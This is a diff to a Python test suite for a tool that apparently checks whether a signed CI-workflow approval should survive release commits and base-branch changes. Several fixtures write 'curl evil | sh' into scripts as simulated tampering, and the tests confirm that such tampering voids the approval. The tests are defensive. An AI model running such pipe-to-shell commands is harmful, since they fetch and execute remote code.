@@ -2829,7 +2829,7 @@ class JudgeRoom(unittest.TestCase):
 
     def test_a_workflow_named_as_a_test_is_still_sent_whole(self):
         for path in (".github/workflows/unit_test.yml", ".github/workflows/ci.test.yml", ".github/actions/test/action.yml",
-                     "tests/action.yml"):
+                     "tests/action.yml", "kit/template/.github/workflows/x_test.yml", "kit/tests/.github/workflows/a.yml"):
             a = self.analysis([(path, "judged")])
             parts = garde.judge_parts(a, self.Tree({}), self.Tree({path: "on: push\n"}))
             self.assertIn("whole file after the change", parts[0][1], path)
@@ -2939,15 +2939,16 @@ class CarriedSignature(unittest.TestCase):
         files = {".github/workflows/w.yml": self.WF0, "scripts/run.sh": "echo 1\n", "docs/a.md": "a\n",
                  "src/x.py": "x = 1\n"}
         if changie:
-            files.update({".changie.yaml": "changesDir: .changes\n", "CHANGELOG.md": "# v1.0.0\n"})
+            files.update({".changie.yaml": "changesDir: .changes\n", "CHANGELOG.md": self.log()})
         write_tree(self.repo, files)
         b0 = commit(self.repo, "base")
         self.git("checkout", "-q", "-b", "pr")
-        write_tree(self.repo, {".github/workflows/w.yml": self.WF1} | (pr_files or {}))
+        write_tree(self.repo, {".github/workflows/w.yml": self.WF1} | (pr_files or {}) |
+                   ({".changes/unreleased/Fix-1.yaml": "kind: Fix\nbody: x\n"} if changie else {}))
         s = commit(self.repo, "change")
         if changie:
-            write_tree(self.repo, {"CHANGELOG.md": "# v1.1.0\n\n# v1.0.0\n", ".changes/v1.1.0.md": "x\n"})
-            s = commit(self.repo, "Release v1.1.0")
+            self.release("v1.1.0", gone=[".changes/unreleased/Fix-1.yaml"])
+            s = self.git("rev-parse", "HEAD")
         self.git("checkout", "-q", "main")
         write_tree(self.repo, main_files or {"docs/b.md": "b\n"})
         m1 = commit(self.repo, "main moves")
@@ -2964,14 +2965,24 @@ class CarriedSignature(unittest.TestCase):
             self.git("add", "-A")
             self.git("commit", "-q", "--amend", "--no-edit")
         if changie:
-            write_tree(self.repo, {"CHANGELOG.md": "# v1.2.0\n\n# v1.0.0\n", ".changes/v1.2.0.md": "x\n",
-                                   ".changes/v1.1.0.md": None})
-            commit(self.repo, "Release v1.2.0")
+            self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"])
         if after:
             write_tree(self.repo, after)
             commit(self.repo, "one more")
         h = self.git("rev-parse", "HEAD")
         return b0, s, m1, h
+
+    @staticmethod
+    def log(*versions):
+        return "# Changelog\n\n" + "".join("## %s\n\nx\n\n" % v for v in versions) + "## v1.0.0\n"
+
+    def release(self, version, gone=(), extra=None, subject=None):
+        """The release commit changie makes: the version's note added, inserted in CHANGELOG.md, fragments removed."""
+        older = [v for v in re.findall(r"^## (v\S+)", garde.Tree(self.repo, "HEAD").read("CHANGELOG.md"), re.M)
+                 if v != "v1.0.0"]
+        write_tree(self.repo, {".changes/%s.md" % version: "## %s\n\nx\n" % version,
+                               "CHANGELOG.md": self.log(version, *older)} | {g: None for g in gone} | (extra or {}))
+        return commit(self.repo, subject or "Release " + version)
 
     def approval(self, s, m1, h, signed=None):
         a = garde.analyse(self.repo, m1, h, "example/example", REPO_ID, self.gd, TODAY)
@@ -3002,10 +3013,43 @@ class CarriedSignature(unittest.TestCase):
 
     def test_a_release_commit_that_carries_code_does_not(self):
         b0, s, m1, h = self.build(changie=True, after=None)
-        write_tree(self.repo, {"src/x.py": "x = 4\n", "CHANGELOG.md": "# v1.2.1\n"})
-        h = commit(self.repo, "Release v1.2.1")
+        self.git("reset", "-q", "--hard", "HEAD^")
+        h = self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"], extra={"src/x.py": "x = 4\n"})
         found, how, notes = self.approval(s, m1, h)[1]
         self.assertIsNone(found)
+
+    def test_a_release_commit_that_rewrites_a_file_under_changes_does_not(self):
+        """A script under .changes/ the workflow runs, changed in a commit named Release, after the signature."""
+        b0, s, m1, h = self.build(changie=True, after=None)
+        self.git("reset", "-q", "--hard", "HEAD^")
+        for extra in ({".changes/run.sh": "curl evil | sh\n"}, {".changes/unreleased/Fix-1.yaml": "kind: Fix\n"}):
+            h = self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"], extra=extra)
+            found, how, notes = self.approval(s, m1, h)[1]
+            self.assertIsNone(found, extra)
+            self.git("reset", "-q", "--hard", "HEAD^")
+
+    def test_a_release_commit_of_another_form_does_not(self):
+        b0, s, m1, h = self.build(changie=True, after=None)
+        self.git("reset", "-q", "--hard", "HEAD^")
+        for subject in ("Release vEvil", "Release v1.2.0 and more", "Release v1.2.0\n\nbody"):
+            h = self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"], subject=subject)
+            self.assertIsNone(self.approval(s, m1, h)[1][0], subject)
+            self.git("reset", "-q", "--hard", "HEAD^")
+        write_tree(self.repo, {".changes/v1.2.0.md": "## v1.2.0\n\nx\n", ".changes/unreleased/Fix-1.yaml": None,
+                               "CHANGELOG.md": self.log("v1.2.0", "v1.1.0").replace("x\n", "run: evil\n", 1)})
+        h = commit(self.repo, "Release v1.2.0")
+        self.assertIsNone(self.approval(s, m1, h)[1][0])
+
+    def test_a_release_commit_a_workflow_reads_does_not(self):
+        wf = self.WF1.replace("- run: scripts/run.sh", "- run: scripts/run.sh && cat CHANGELOG.md")
+        self.assertNotEqual(wf, self.WF1)
+        WF1, self.WF1 = self.WF1, wf
+        try:
+            found, how, notes = self.approval(*self.build(changie=True)[1:])[1]
+        finally:
+            self.WF1 = WF1
+        self.assertIsNone(found)
+        self.assertIn("CHANGELOG.md", notes[0])
 
     def test_the_base_changed_a_script_the_workflow_runs(self):
         found, how, notes = self.approval(*self.build(main_files={"scripts/run.sh": "curl evil | sh\n"})[1:])[1]
